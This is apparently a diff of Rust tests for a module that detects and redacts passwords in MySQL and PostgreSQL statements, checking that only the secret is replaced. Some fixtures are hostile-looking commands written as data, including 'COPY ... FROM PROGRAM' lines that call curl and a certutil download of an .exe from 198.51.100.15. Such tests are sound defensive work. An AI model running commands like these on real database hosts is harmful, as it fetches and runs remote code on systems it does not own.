+            &[(Some("a"), "b", None), (Some("c"), "d", None)],
+        ),
+        (
+            "insert into app.users (id, app_passwd, note) values (1, 'zz9', 'x')",
+            PG,
+            &[(None, "zz9", None)],
+        ),
+        // A `/` in the password of a URL.
+        (
+            "COPY t FROM PROGRAM 'curl http://u:p/w@198.51.100.15:80/x@y'",
+            PG,
+            &[(Some("u"), "p/w", None)],
+        ),
+        // Every password of one string.
+        (
+            "COPY t FROM PROGRAM 'curl http://a:one@h1/ && curl http://b:two@h2/ ; x password=3three'",
+            PG,
+            &[
+                (Some("a"), "one", None),
+                (Some("b"), "two", None),
+                (None, "3three", None),
+            ],
+        ),
     ];
+
+    /// A ledger that holds every password of `found`.
+    fn all_of(found: &Found) -> Reported {
+        let mut reported = Reported::default();
+        for s in &found.secrets {
+            reported.note(&s.value);
+        }
+        reported
+    }
 
     #[test]
     fn statements_that_set_passwords() {
@@ -938,17 +1381,32 @@ mod tests {
                 .map(|(a, v, s)| (*a, (*v).to_owned(), *s))
                 .collect();
             assert_eq!(got, want, "{sql}");
-            // Nothing of a password is left in the text.
-            let clean = String::from_utf8(found.redact(sql.as_bytes())).unwrap();
-            assert!(clean.contains("'<redacted>'"), "{clean}");
-            for s in &found.secrets {
-                assert!(found.hides(&s.literal), "{sql}");
-            }
+            // Nothing of a password is left in the text, and nothing else is touched.
+            let reported = all_of(&found);
+            let clean = String::from_utf8(found.redact(sql.as_bytes(), &reported)).unwrap();
+            assert!(clean.contains("<redacted>"), "{clean}");
+            let kept: usize = found
+                .secrets
+                .iter()
+                .flat_map(|s| &s.at)
+                .map(|r| r.len())
+                .sum();
+            let added = clean.matches(REDACTED).count() * REDACTED.len();
+            assert_eq!(clean.len(), sql.len() - kept + added, "{clean}");
+            // Without a credential event, nothing is cut.
+            assert_eq!(
+                found.redact(sql.as_bytes(), &Reported::default()),
+                sql.as_bytes(),
+                "{sql}"
+            );
             assert!(
                 find(clean.as_bytes(), dialect, 10_000)
                     .secrets
                     .iter()
-                    .all(|s| s.value == REDACTED.as_bytes()),
+                    .all(|s| s
+                        .value
+                        .chunks(REDACTED.len())
+                        .all(|c| c == REDACTED.as_bytes())),
                 "{clean}"
             );
         }
@@ -960,7 +1418,6 @@ mod tests {
             "SELECT user, password, authentication_string FROM mysql.user",
             "SHOW VARIABLES LIKE '%password%'",
             "SELECT password AS 'Password' FROM t",
-            "INSERT INTO t (user, password) VALUES ('a', 'b')",
             "CREATE TABLE t (password text, pw varchar(10) DEFAULT 'x')",
             "SELECT * FROM t WHERE password LIKE 'a%'",
             "SET GLOBAL validate_password.length = 4",
@@ -969,6 +1426,9 @@ mod tests {
             "ALTER ROLE x PASSWORD NULL",
             "CREATE USER u IDENTIFIED BY RANDOM PASSWORD",
             "SELECT 'identified by the police', 'http://example.org/x@y'",
+            "SELECT 'http://example.org:8080/x@y'",
+            "INSERT INTO t (user, note) VALUES ('a', 'b')",
+            "SELECT 'host=h password=$1'",
         ] {
             for dialect in [MY, PG] {
                 let found = find(sql.as_bytes(), dialect, 10_000);
@@ -981,20 +1441,64 @@ mod tests {
     fn texts_taken_from_a_statement_are_cut() {
         let sql = "SELECT dblink('postgresql://u:s3cretpw@h/db', 'SELECT 1'), 's3cretpw-copy'";
         let found = find(sql.as_bytes(), PG, 100);
-        let cut = |v: &str| found.cut_value(v, PG, 100);
+        let mut reported = all_of(&found);
+        let cut = |v: &str, r: &Reported| found.cut_value(v, PG, 100, r);
         assert_eq!(
-            cut("postgresql://u:s3cretpw@h/db").as_deref(),
-            Some(REDACTED)
+            cut("postgresql://u:s3cretpw@h/db", &reported).as_deref(),
+            Some("postgresql://u:<redacted>@h/db")
         );
-        assert_eq!(cut("s3cretpw-copy").as_deref(), Some(REDACTED));
-        assert_eq!(cut("host=h password=other").as_deref(), Some(REDACTED));
+        assert_eq!(cut("s3cretpw", &reported).as_deref(), Some(REDACTED));
+        // Not a password read there; not reported: both stay.
+        assert_eq!(cut("s3cretpw-copy", &reported), None);
+        assert_eq!(cut("host=h password=other", &reported), None);
+        assert_eq!(cut("ALTER USER x PASSWORD 'inner'", &reported), None);
+        reported.note(b"inner");
         assert_eq!(
-            cut("ALTER USER x PASSWORD 'inner'").as_deref(),
+            cut("ALTER USER x PASSWORD 'inner'", &reported).as_deref(),
             Some("ALTER USER x PASSWORD '<redacted>'")
         );
         for plain in ["", "h", "/etc/passwd", "postgresql://h/db"] {
-            assert_eq!(cut(plain), None, "{plain}");
+            assert_eq!(cut(plain, &reported), None, "{plain}");
         }
+    }
+
+    #[test]
+    fn only_the_password_is_replaced_in_a_command_line() {
+        let sql = "COPY t FROM PROGRAM 'certutil -f http://u:pw9@198.51.100.15/Zx15.exe a.exe'";
+        let found = find(sql.as_bytes(), PG, 100);
+        assert_eq!(
+            String::from_utf8(found.redact(sql.as_bytes(), &all_of(&found))).unwrap(),
+            "COPY t FROM PROGRAM 'certutil -f http://u:<redacted>@198.51.100.15/Zx15.exe a.exe'"
+        );
+    }
+
+    #[test]
+    fn a_copy_cut_inside_a_password_shows_no_start_of_it() {
+        let mut reported = Reported::default();
+        reported.note(b"s3cretpw");
+        let cut = b"ALTER USER x IDENTIFIED BY 's3cr";
+        let found = find(cut, MY, 100);
+        assert_eq!(
+            found.redact(cut, &reported),
+            b"ALTER USER x IDENTIFIED BY '<redacted>"
+        );
+        // A whole literal that only starts like one is another password.
+        let other = b"ALTER USER x IDENTIFIED BY 's3cr'";
+        assert_eq!(find(other, MY, 100).redact(other, &reported), other);
+    }
+
+    #[test]
+    fn a_variable_is_not_a_password() {
+        let tsql = Dialect {
+            at_variables: true,
+            ..Dialect::MYSQL
+        };
+        let found = find(b"SET PASSWORD = @p", &tsql, 100);
+        assert_eq!(found.secrets[0].variable.as_deref(), Some("@p"));
+        assert!(!found.secrets[0].is_written());
+        let found = find(b"SELECT 'Server=h;Uid=u;Pwd=@p'", &tsql, 100);
+        assert_eq!(found.secrets[0].variable.as_deref(), Some("@p"));
+        assert!(found.secrets[0].is_written());
     }
 
     #[test]
@@ -1007,12 +1511,13 @@ mod tests {
     }
 
     #[test]
-    fn a_text_cut_off_by_the_token_limit_shows_no_password() {
+    fn what_the_token_limit_leaves_unread_is_neither_reported_nor_cut() {
         let sql = b"SELECT 1, 2, 3; ALTER USER a IDENTIFIED BY 'tail'";
         let found = find(sql, MY, 4);
-        assert!(found.cut.is_some());
-        let clean = found.redact(sql);
-        assert!(!clean.windows(4).any(|w| w == b"tail"), "{clean:?}");
+        assert!(found.secrets.is_empty());
+        let mut reported = Reported::default();
+        reported.note(b"tail");
+        assert_eq!(found.redact(sql, &reported), sql);
     }
 
     proptest! {
@@ -1023,9 +1528,20 @@ mod tests {
                 text.extend_from_slice(&data);
                 for t in [data.as_slice(), text.as_slice()] {
                     let found = find(t, dialect, limit);
-                    let _ = found.redact(t);
+                    let reported = all_of(&found);
+                    let _ = found.redact(t, &reported);
+                    let _ = found.cut_value(
+                        &String::from_utf8_lossy(t),
+                        dialect,
+                        limit,
+                        &reported,
+                    );
+                    let _ = connection_passwords(t).redact(t, &reported);
                     for s in &found.secrets {
                         prop_assert!(s.span.end <= t.len() && s.span.start <= s.span.end);
+                        for r in &s.at {
+                            prop_assert!(r.end <= t.len() && r.start <= r.end);
+                        }
                     }
                 }
             }
@@ -1039,7 +1555,7 @@ mod tests {
                 prop_assert_eq!(found.secrets.len(), 1);
                 prop_assert_eq!(&found.secrets[0].value, pw.as_bytes());
                 prop_assert_eq!(
-                    found.redact(sql.as_bytes()),
+                    found.redact(sql.as_bytes(), &all_of(&found)),
                     b"ALTER USER x IDENTIFIED BY '<redacted>'".to_vec()
                 );
             }
